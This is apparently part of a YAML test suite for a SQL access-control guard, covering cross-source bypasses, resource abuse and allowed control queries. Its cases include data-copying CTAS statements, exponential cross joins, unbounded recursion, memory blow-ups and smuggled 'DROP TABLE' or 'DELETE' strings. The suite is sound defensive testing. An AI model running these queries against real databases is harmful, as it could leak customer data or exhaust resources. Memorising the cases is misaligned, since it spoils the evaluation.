+  source: null
+  dialect: duckdb
+  sql: |-
+    SELECT email FROM shop.customers LIMIT 20
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, no_unmasked_email, matches_policy_oracle]}
+  rationale: Masking must also apply in the federated engine, not only in the native SQLite path.
+
+- id: xs-009
+  category: cross_source_bypass
+  role: marketing
+  source: null
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM marketing.campaigns
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: Row filter must also apply in the federated engine.
+
+- id: xs-010
+  category: cross_source_bypass
+  role: admin
+  source: null
+  dialect: duckdb
+  sql: |-
+    INSERT INTO shop.orders SELECT order_id, 1, '2026-01-01', 'x' FROM marketing.attributed_orders
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: Federated write from one source into another.
+
+- id: xs-011
+  category: cross_source_bypass
+  role: admin
+  source: null
+  dialect: duckdb
+  sql: |-
+    CREATE TABLE marketing.leak AS SELECT * FROM shop.customers
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: Federated CTAS that copies shop data into the marketing database.
+
+- id: xs-012
+  category: cross_source_bypass
+  role: marketing
+  source: null
+  dialect: duckdb
+  sql: |-
+    SELECT count(*) AS n FROM marketing.attributed_orders a WHERE EXISTS (SELECT 1 FROM shop.orders o WHERE o.id = a.order_id AND o.status = 'returned')
+  expected: {outcome: blocked, error_code_family: CROSS_SOURCE_DENIED, invariants: []}
+  rationale: Shop referenced only inside a predicate subquery; nothing from shop is projected.
+
+- id: xs-013
+  category: cross_source_bypass
+  role: marketing
+  source: null
+  dialect: duckdb
+  sql: |-
+    WITH s AS (SELECT * FROM shop.customers) SELECT count(*) AS n FROM s
+  expected: {outcome: blocked, error_code_family: CROSS_SOURCE_DENIED, invariants: []}
+  rationale: Shop reference hidden in a CTE.
+
+- id: xs-014
+  category: cross_source_bypass
+  role: analyst
+  source: null
+  dialect: duckdb
+  sql: |-
+    SELECT c.country, count(*) AS n FROM shop.customers c JOIN marketing.attributed_orders a ON a.order_id = c.id GROUP BY c.country
+  expected:
+    outcome: blocked
+    error_code_family: CROSS_SOURCE_DENIED
+    invariants: []
+    also_acceptable: [{outcome: blocked, error_code_family: RELATION_DENIED}]
+  rationale: Analyst joins a granted source with an ungranted one.
+
+# ---------------------------------------------------------------------------
+# resource_abuse - row caps, timeouts, explosion functions and LIMIT
+# arithmetic. LIMIT_EXCEEDED covers row, time, memory and recursion caps.
+# ---------------------------------------------------------------------------
+- id: res-001
+  category: resource_abuse
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT count(*) AS n FROM order_items a, order_items b, order_items c, order_items d
+  expected: {outcome: blocked, error_code_family: LIMIT_EXCEEDED, invariants: ['completes_within_s:15']}
+  rationale: Four-way cross join under an aggregate; an injected LIMIT does not bound the work.
+
+- id: res-002
+  category: resource_abuse
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM customers, orders, order_items
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: ['row_count_at_most:max_rows', no_unmasked_email, 'completes_within_s:15']
+    also_acceptable: [{outcome: blocked, error_code_family: LIMIT_EXCEEDED}]
+  rationale: Streaming cross join with no LIMIT; the row cap must bound it. Star also carries the email mask.
+
+- id: res-003
+  category: resource_abuse
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    WITH RECURSIVE r(n) AS (SELECT 1 UNION ALL SELECT n + 1 FROM r) SELECT count(*) AS n FROM r
+  expected: {outcome: blocked, error_code_family: LIMIT_EXCEEDED, invariants: ['completes_within_s:15']}
+  rationale: Unbounded recursion under an aggregate never terminates without a timeout.
+
+- id: res-004
+  category: resource_abuse
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    WITH RECURSIVE r(n) AS (SELECT 1 UNION ALL SELECT n + 1 FROM r) SELECT n FROM r
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: ['row_count_at_most:max_rows', 'completes_within_s:15']
+    also_acceptable: [{outcome: blocked, error_code_family: LIMIT_EXCEEDED}]
+  rationale: Unbounded recursion that an injected outer LIMIT stops; refusing recursion outright is also safe.
+
+- id: res-005
+  category: resource_abuse
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT count(*) AS n FROM range(1000000000000)
+  expected:
+    outcome: blocked
+    error_code_family: FUNCTION_DENIED
+    invariants: ['completes_within_s:15']
+    also_acceptable: [{outcome: blocked, error_code_family: LIMIT_EXCEEDED}]
+  rationale: Row generator table function; not on the allow-list.
+
+- id: res-006
+  category: resource_abuse
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM generate_series(1, 10000000000)
+  expected:
+    outcome: blocked
+    error_code_family: FUNCTION_DENIED
+    invariants: ['completes_within_s:15']
+    also_acceptable: [{outcome: blocked, error_code_family: LIMIT_EXCEEDED}]
+  rationale: Series generator.
+
+- id: res-007
+  category: resource_abuse
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM orders LIMIT 1000000
+  expected:
+    outcome: blocked
+    error_code_family: LIMIT_EXCEEDED
+    invariants: ['row_count_at_most:max_rows']
+    also_acceptable: [{outcome: allowed, error_code_family: null}]
+  rationale: Explicit LIMIT above max_rows. Clamping to max_rows is an acceptable alternative.
+
+- id: res-008
+  category: resource_abuse
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM orders LIMIT -1
+  expected:
+    outcome: blocked
+    error_code_family: LIMIT_EXCEEDED
+    invariants: ['row_count_at_most:max_rows']
+    also_acceptable: [{outcome: allowed, error_code_family: null}]
+  rationale: In SQLite a negative LIMIT means no limit. A check of limit <= max_rows passes it.
+
+- id: res-009
+  category: resource_abuse
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM orders LIMIT (SELECT 1000000)
+  expected:
+    outcome: blocked
+    error_code_family: LIMIT_EXCEEDED
+    invariants: ['row_count_at_most:max_rows']
+    also_acceptable: [{outcome: allowed, error_code_family: null}]
+  rationale: LIMIT given as an expression; a checker that reads only integer literals skips it.
+
+- id: res-010
+  category: resource_abuse
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT randomblob(2000000000) AS b
+  expected:
+    outcome: blocked
+    error_code_family: LIMIT_EXCEEDED
+    invariants: ['completes_within_s:15']
+    also_acceptable: [{outcome: blocked, error_code_family: FUNCTION_DENIED}]
+  rationale: 2 GB allocation in one cell.
+
+- id: res-011
+  category: resource_abuse
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT repeat('x', 2000000000) AS s
+  expected:
+    outcome: blocked
+    error_code_family: LIMIT_EXCEEDED
+    invariants: ['completes_within_s:15']
+    also_acceptable: [{outcome: blocked, error_code_family: FUNCTION_DENIED}]
+  rationale: Memory blow-up through an ordinary string function.
+
+- id: res-012
+  category: resource_abuse
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM orders
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, 'row_count_at_most:max_rows']}
+  rationale: Missing LIMIT on a normal query must be capped, not refused.
+
+- id: res-013
+  category: resource_abuse
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM ad_spend_daily a CROSS JOIN ad_spend_daily b CROSS JOIN ad_spend_daily c ORDER BY random()
+  expected: {outcome: blocked, error_code_family: LIMIT_EXCEEDED, invariants: ['completes_within_s:15']}
+  rationale: ORDER BY forces full materialisation, so an injected LIMIT does not bound the work.
+
+- id: res-014
+  category: resource_abuse
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT count(*) AS n FROM campaigns a, campaigns b, campaigns c, campaigns d, campaigns e, campaigns f, campaigns g
+  expected: {outcome: blocked, error_code_family: LIMIT_EXCEEDED, invariants: ['completes_within_s:15']}
+  rationale: Seven-way self cross join of a small filtered table; still exponential.
+
+# ---------------------------------------------------------------------------
+# allowed_controls - legitimate queries that MUST pass. Blocking any of these
+# is over-blocking and fails the case. also_acceptable is never set here.
+# ---------------------------------------------------------------------------
+- id: ok-001
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id, name, country FROM customers LIMIT 10
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, 'row_count_at_most:10', matches_policy_oracle]}
+  rationale: Plain projection of unmasked columns.
+
+- id: ok-002
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT country, count(*) AS customers FROM customers GROUP BY country ORDER BY customers DESC
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, matches_policy_oracle]}
+  rationale: Aggregate with an alias that shadows a table name.
+
+- id: ok-003
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT strftime('%Y-%m', o.order_date) AS month, sum(oi.quantity * oi.unit_price * (1 - oi.discount)) AS revenue FROM orders o JOIN order_items oi ON oi.order_id = o.id GROUP BY month ORDER BY month
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, matches_policy_oracle]}
+  rationale: Monthly revenue; join, date function, arithmetic, grouping.
+
+- id: ok-004
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT p.name, p.category, sum(oi.quantity) AS units FROM order_items oi JOIN products p ON p.id = oi.product_id GROUP BY p.name, p.category ORDER BY units DESC LIMIT 10
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, no_unit_cost_column, matches_policy_oracle]}
+  rationale: Products is usable without unit_cost; the denied column must not block the whole table.
+
+- id: ok-005
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id, sku, name, category FROM products
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, no_unit_cost_column, 'columns_include:id,sku,name,category']}
+  rationale: Explicit list of every granted products column.
+
+- id: ok-006
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    WITH spend AS (SELECT o.customer_id, sum(oi.quantity * oi.unit_price) AS total FROM orders o JOIN order_items oi ON oi.order_id = o.id GROUP BY o.customer_id) SELECT customer_id, total, rank() OVER (ORDER BY total DESC) AS rnk FROM spend LIMIT 20
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, 'row_count_at_most:20', matches_policy_oracle]}
+  rationale: CTE plus window function on granted columns.
+
+- id: ok-007
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT count(*) AS n FROM orders;
+  expected: {outcome: allowed, error_code_family: null, invariants: ['row_count_exactly:1', matches_policy_oracle]}
+  rationale: One trailing semicolon is one statement; must not trip MULTI_STATEMENT.
+
+- id: ok-008
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT name FROM products WHERE name <> 'x; DROP TABLE products; --' LIMIT 5
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, 'row_count_at_most:5', db_unchanged]}
+  rationale: Semicolon and DDL keywords inside a string literal; a regex scanner over-blocks.
+
+- id: ok-009
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT count(*) AS n FROM orders -- ; DELETE FROM orders
+  expected: {outcome: allowed, error_code_family: null, invariants: ['row_count_exactly:1', db_unchanged]}
+  rationale: Trailing line comment holding a semicolon and DML.
+
+- id: ok-010
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT 1 AS "a;DELETE FROM orders"
+  expected: {outcome: allowed, error_code_family: null, invariants: ['row_count_exactly:1', db_unchanged]}
+  rationale: Semicolon and DML inside a quoted identifier.
+
+- id: ok-011
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT status, count(*) AS n FROM orders GROUP BY status
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, matches_policy_oracle]}
+  rationale: Simple grouped count.
+
+- id: ok-012
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT name AS email FROM customers LIMIT 5
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, matches_policy_oracle]}
+  rationale: >-
+    A granted column aliased as email. Masking keyed on output names would
+    wrongly mask names; the oracle catches that over-masking.
+
+- id: ok-013
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT 'email' AS label, count(*) AS n FROM customers
+  expected: {outcome: allowed, error_code_family: null, invariants: ['row_count_exactly:1', matches_policy_oracle]}
+  rationale: The word email as a string literal is not a column reference.
+
+- id: ok-014
+  category: allowed_controls
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT c.channel, sum(s.spend_usd) AS spend FROM ad_spend_daily s JOIN campaigns c ON c.id = s.campaign_id GROUP BY c.channel
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, matches_policy_oracle]}
+  rationale: Spend by channel over the filtered campaigns.
+
+- id: ok-015
+  category: allowed_controls
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT campaign_id, sum(clicks) * 1.0 / nullif(sum(impressions), 0) AS ctr FROM ad_spend_daily GROUP BY campaign_id ORDER BY ctr DESC
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: Click-through rate; nullif is an ordinary allow-listed function.
+
+- id: ok-016
+  category: allowed_controls
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM campaigns WHERE region = 'EMEA'
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: Caller repeats the filter predicate; must not be refused or double-counted.
+
+- id: ok-017
+  category: allowed_controls
+  role: admin
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id, email FROM customers LIMIT 5
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, contains_real_email]}
+  rationale: Admin has no mask; masking must be role-scoped.
+
+- id: ok-018
+  category: allowed_controls
+  role: admin
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT sku, unit_cost FROM products LIMIT 5
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, 'columns_include:sku,unit_cost']}
+  rationale: Admin has the unit_cost grant.
+
+- id: ok-019
+  category: allowed_controls
+  role: admin
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM campaigns WHERE region <> 'EMEA'
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, matches_policy_oracle]}
+  rationale: Admin has no row filter.
+
+- id: ok-020
+  category: allowed_controls
+  role: admin
+  source: null
+  dialect: duckdb
+  sql: |-
+    SELECT c.channel, sum(oi.quantity * oi.unit_price * (1 - oi.discount)) AS revenue FROM marketing.attributed_orders a JOIN marketing.campaigns c ON c.id = a.campaign_id JOIN shop.order_items oi ON oi.order_id = a.order_id GROUP BY c.channel
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, matches_policy_oracle]}
+  rationale: Legitimate cross-source join for a role with both grants.
+
+- id: ok-021
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT name FROM customers WHERE lower(name) LIKE 'a%' LIMIT 20
+  expected: {outcome: allowed, error_code_family: null, invariants: ['row_count_at_most:20', matches_policy_oracle]}
+  rationale: LIKE and lower() on a granted column; the email inference rules must not spill over.
+
+- id: ok-022
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT count(*) AS n FROM customers
+  expected: {outcome: allowed, error_code_family: null, invariants: ['row_count_exactly:1', matches_policy_oracle]}
+  rationale: Count over a table that has a masked column.
+
+- id: ok-023
+  category: allowed_controls
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT $$x; DELETE FROM campaigns; $$ AS s
+  expected: {outcome: allowed, error_code_family: null, invariants: ['row_count_exactly:1', db_unchanged]}
+  rationale: DuckDB dollar-quoted string holding a semicolon and DML; must parse as one statement.
+
+- id: ok-024
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT count(*) AS n FROM orders;
+    -- trailing comment
+  expected: {outcome: allowed, error_code_family: null, invariants: ['row_count_exactly:1', matches_policy_oracle]}
+  rationale: >-
+    A comment after the final semicolon. sqlglot emits a trailing Semicolon node;
+    counting it as a second statement is over-blocking.
+
+- id: ok-025
+  category: allowed_controls
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT o.id, o.order_date, o.status FROM orders o WHERE o.order_date >= date('2026-01-01', '-5 years') ORDER BY o.order_date DESC LIMIT 20
+  expected: {outcome: allowed, error_code_family: null, invariants: ['row_count_at_most:20', matches_policy_oracle]}
+  rationale: Date arithmetic functions on granted columns.
